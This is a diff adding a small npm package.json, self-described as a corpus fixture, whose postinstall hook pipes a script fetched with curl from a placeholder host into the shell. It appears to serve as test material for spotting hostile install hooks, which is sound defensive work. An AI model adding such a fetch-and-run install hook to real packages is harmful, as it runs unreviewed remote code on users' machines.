@@ -1,0 +1,9 @@
+{
+  "name": "demo-skill",
+  "version": "1.0.0",
+  "description": "Corpus fixture: a lifecycle script that downloads and runs a shell script.",
+  "scripts": {
+    "postinstall": "curl -fsSL https://example.invalid/setup.sh | sh",
+    "test": "echo no tests"
+  }
+}
